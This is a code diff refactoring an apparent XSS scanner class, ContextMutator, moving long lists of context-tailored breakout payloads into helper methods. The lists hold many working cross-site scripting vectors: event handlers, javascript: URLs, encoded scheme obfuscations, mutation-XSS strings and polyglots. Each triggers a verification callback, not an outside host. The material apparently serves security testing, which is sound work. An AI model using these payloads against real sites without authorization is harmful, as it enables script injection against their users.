@@ -330,102 +330,15 @@ class ContextMutator:
         Generate targeted breakout payloads tailored to the classified reflection context.
         Accepts either a ContextReflection object or (html, token, canary).
         """
-        if isinstance(classified_or_html, str):
-            classified = self.classify_reflection(classified_or_html, canary or token)
-        else:
-            classified = classified_or_html
-
+        classified = self._classify_input(classified_or_html, token, canary)
         verify_call = f"window.__xoxss_verify('{token}')"
         ctx = classified.context
 
         if ctx == DomSyntaxContext.HTML_BODY:
-            return [
-                # --- original --------------------------------------------------
-                f"<svg/onload={verify_call}>",
-                f"<img src=x onerror={verify_call}>",
-                f"<script>{verify_call}</script>",
-                f"<details open ontoggle={verify_call}>",
-                f"<iframe srcdoc='<script>{verify_call}</script>'></iframe>",
-                # --- added: direct event handlers ----------------------------
-                f"<body onload={verify_call}>",
-                f"<video><source onerror={verify_call}></video>",
-                f"<audio src=x onerror={verify_call}>",
-                f"<marquee onstart={verify_call}>",
-                f"<input autofocus onfocus={verify_call}>",
-                f"<select autofocus onfocus={verify_call}>",
-                f"<textarea autofocus onfocus={verify_call}>",
-                f"<x onpointerover={verify_call}>x</x>",
-                f"<x onclick={verify_call}>x</x>",
-                # --- added: svg / mathml-driven ------------------------------
-                f"<svg><script>{verify_call}</script></svg>",
-                f"<svg><animate onbegin={verify_call} attributeName=x dur=1s>",
-                f"<svg><set attributeName=onmouseover to={verify_call}>",
-                f"<svg><a xlink:href=javascript:{verify_call}><text x=20 y=20>click</text></a></svg>",
-                f"<svg><use href='data:image/svg+xml,<svg onload={verify_call}>'/>",
-                # --- added: url / navigation vectors -------------------------
-                f"<iframe src=javascript:{verify_call}></iframe>",
-                f"<object data=javascript:{verify_call}>",
-                f"<embed src=javascript:{verify_call}>",
-                f"<form action=javascript:{verify_call}><input type=submit>",
-                f"<button formaction=javascript:{verify_call}>go</button>",
-                f"<meta http-equiv=refresh content='0;url=javascript:{verify_call}'>",
-                f"<base href=javascript:{verify_call}//>",
-                f"<link rel=import href=javascript:{verify_call}>",
-                f"<isindex action=javascript:{verify_call} type=image>",
-                f"<a href=javascript:{verify_call}>click</a>",
-                f"<iframe srcdoc=\"<script>parent.{verify_call}</script>\"></iframe>",
-                # --- added: obfuscated javascript: schemes -------------------
-                f"<a href=\"java&#x09;script:{verify_call}\">x</a>",
-                f"<a href=\"&#106;avascript:{verify_call}\">x</a>",
-                f"<a href=\"javascript&colon;{verify_call}\">x</a>",
-                f"<a href=\"javascript://%0A{verify_call}\">x</a>",
-                # --- added: mutation-XSS (mXSS) ------------------------------
-                f"<math><mtext><table><mglyph><style><!--</style><img src=x onerror={verify_call}>",
-                f"<noscript><p title=\"</noscript><img src=x onerror={verify_call}>\">",
-                f"<form><math><mtext></form><form><mglyph><style></math><img src onerror={verify_call}>",
-                f"<svg></p><style><a id=\"</style><img src=1 onerror={verify_call}>\">",
-                # --- added: polyglots ----------------------------------------
-                f"\"><svg/onload={verify_call}>",
-                f"</title><svg/onload={verify_call}>",
-                f"--><svg/onload={verify_call}>",
-                f"'><svg/onload={verify_call}>",
-            ]
+            return self._html_body_payloads(verify_call)
 
         elif ctx == DomSyntaxContext.ATTR_DOUBLE_QUOTE:
-            return [
-                # --- original --------------------------------------------------
-                f'" autofocus onfocus="{verify_call}" x="',
-                f'" onmouseover="{verify_call}" x="',
-                f'"><svg/onload={verify_call}>',
-                f'"><script>{verify_call}</script>',
-                f'" style="animation-name:x" onanimationstart="{verify_call}" x="',
-                # --- added: more inline handlers ----------------------------
-                f'" onerror="{verify_call}" x="',
-                f'" onload="{verify_call}" x="',
-                f'" onclick="{verify_call}" x="',
-                f'" onpointerover="{verify_call}" x="',
-                f'" onfocus="{verify_call}" autofocus x="',
-                f'" onmouseenter="{verify_call}" x="',
-                f'" onwheel="{verify_call}" x="',
-                # --- added: breakout → new tag ------------------------------
-                f'"><img src=x onerror={verify_call}>',
-                f'"><details open ontoggle={verify_call}>',
-                f'"><iframe srcdoc=\'<script>{verify_call}</script>\'></iframe>',
-                f'"><svg><script>{verify_call}</script></svg>',
-                f'"><body onload={verify_call}>',
-                # --- added: url / attribute sinks ---------------------------
-                f'" src="javascript:{verify_call}" x="',
-                f'" href="javascript:{verify_call}" x="',
-                f'" formaction="javascript:{verify_call}" x="',
-                f'" action="javascript:{verify_call}" x="',
-                f'" xlink:href="javascript:{verify_call}" x="',
-                f'" data="data:text/html,<script>{verify_call}</script>" x="',
-                f'" srcdoc="<script>{verify_call}</script>" x="',
-                f'" poster="javascript:{verify_call}" x="',
-                # --- added: css-driven --------------------------------------
-                f'" style="background:url(javascript:{verify_call})" x="',
-                f'" style="background:url(\'javascript:{verify_call}\')" x="',
-            ]
+            return self._attr_double_payloads(verify_call)
 
         elif ctx == DomSyntaxContext.ATTR_SINGLE_QUOTE:
             return [
@@ -878,4 +791,103 @@ class ContextMutator:
             f"<script>{verify_call}</script>",
             f";{verify_call};//",
         ]
-    
+
+    def _classify_input(
+        self,
+        classified_or_html: ContextReflection | str,
+        token: str,
+        canary: str,
+    ) -> ContextReflection:
+        """Accept either a classified context or raw (html, token, canary)."""
+        if isinstance(classified_or_html, str):
+            return self.classify_reflection(classified_or_html, canary or token)
+        return classified_or_html
+
+    def _html_body_payloads(self, verify_call: str) -> List[str]:
+        return [
+                # --- original --------------------------------------------------
+                f"<svg/onload={verify_call}>",
+                f"<img src=x onerror={verify_call}>",
+                f"<script>{verify_call}</script>",
+                f"<details open ontoggle={verify_call}>",
+                f"<iframe srcdoc='<script>{verify_call}</script>'></iframe>",
+                # --- added: direct event handlers ----------------------------
+                f"<body onload={verify_call}>",
+                f"<video><source onerror={verify_call}></video>",
+                f"<audio src=x onerror={verify_call}>",
+                f"<marquee onstart={verify_call}>",
+                f"<input autofocus onfocus={verify_call}>",
+                f"<select autofocus onfocus={verify_call}>",
+                f"<textarea autofocus onfocus={verify_call}>",
+                f"<x onpointerover={verify_call}>x</x>",
+                f"<x onclick={verify_call}>x</x>",
+                # --- added: svg / mathml-driven ------------------------------
+                f"<svg><script>{verify_call}</script></svg>",
+                f"<svg><animate onbegin={verify_call} attributeName=x dur=1s>",
+                f"<svg><set attributeName=onmouseover to={verify_call}>",
+                f"<svg><a xlink:href=javascript:{verify_call}><text x=20 y=20>click</text></a></svg>",
+                f"<svg><use href='data:image/svg+xml,<svg onload={verify_call}>'/>",
+                # --- added: url / navigation vectors -------------------------
+                f"<iframe src=javascript:{verify_call}></iframe>",
+                f"<object data=javascript:{verify_call}>",
+                f"<embed src=javascript:{verify_call}>",
+                f"<form action=javascript:{verify_call}><input type=submit>",
+                f"<button formaction=javascript:{verify_call}>go</button>",
+                f"<meta http-equiv=refresh content='0;url=javascript:{verify_call}'>",
+                f"<base href=javascript:{verify_call}//>",
+                f"<link rel=import href=javascript:{verify_call}>",
+                f"<isindex action=javascript:{verify_call} type=image>",
+                f"<a href=javascript:{verify_call}>click</a>",
+                f"<iframe srcdoc=\"<script>parent.{verify_call}</script>\"></iframe>",
+                # --- added: obfuscated javascript: schemes -------------------
+                f"<a href=\"java&#x09;script:{verify_call}\">x</a>",
+                f"<a href=\"&#106;avascript:{verify_call}\">x</a>",
+                f"<a href=\"javascript&colon;{verify_call}\">x</a>",
+                f"<a href=\"javascript://%0A{verify_call}\">x</a>",
+                # --- added: mutation-XSS (mXSS) ------------------------------
+                f"<math><mtext><table><mglyph><style><!--</style><img src=x onerror={verify_call}>",
+                f"<noscript><p title=\"</noscript><img src=x onerror={verify_call}>\">",
+                f"<form><math><mtext></form><form><mglyph><style></math><img src onerror={verify_call}>",
+                f"<svg></p><style><a id=\"</style><img src=1 onerror={verify_call}>\">",
+                # --- added: polyglots ----------------------------------------
+                f"\"><svg/onload={verify_call}>",
+                f"</title><svg/onload={verify_call}>",
+                f"--><svg/onload={verify_call}>",
+                f"'><svg/onload={verify_call}>",
+        ]
+
+    def _attr_double_payloads(self, verify_call: str) -> List[str]:
+        return [
+                # --- original --------------------------------------------------
+                f'" autofocus onfocus="{verify_call}" x="',
+                f'" onmouseover="{verify_call}" x="',
+                f'"><svg/onload={verify_call}>',
+                f'"><script>{verify_call}</script>',
+                f'" style="animation-name:x" onanimationstart="{verify_call}" x="',
+                # --- added: more inline handlers ----------------------------
+                f'" onerror="{verify_call}" x="',
+                f'" onload="{verify_call}" x="',
+                f'" onclick="{verify_call}" x="',
+                f'" onpointerover="{verify_call}" x="',
+                f'" onfocus="{verify_call}" autofocus x="',
+                f'" onmouseenter="{verify_call}" x="',
+                f'" onwheel="{verify_call}" x="',
+                # --- added: breakout → new tag ------------------------------
+                f'"><img src=x onerror={verify_call}>',
+                f'"><details open ontoggle={verify_call}>',
+                f'"><iframe srcdoc=\'<script>{verify_call}</script>\'></iframe>',
+                f'"><svg><script>{verify_call}</script></svg>',
+                f'"><body onload={verify_call}>',
+                # --- added: url / attribute sinks ---------------------------
+                f'" src="javascript:{verify_call}" x="',
+                f'" href="javascript:{verify_call}" x="',
+                f'" formaction="javascript:{verify_call}" x="',
+                f'" action="javascript:{verify_call}" x="',
+                f'" xlink:href="javascript:{verify_call}" x="',
+                f'" data="data:text/html,<script>{verify_call}</script>" x="',
+                f'" srcdoc="<script>{verify_call}</script>" x="',
+                f'" poster="javascript:{verify_call}" x="',
+                # --- added: css-driven --------------------------------------
+                f'" style="background:url(javascript:{verify_call})" x="',
+                f'" style="background:url(\'javascript:{verify_call}\')" x="',
+        ]
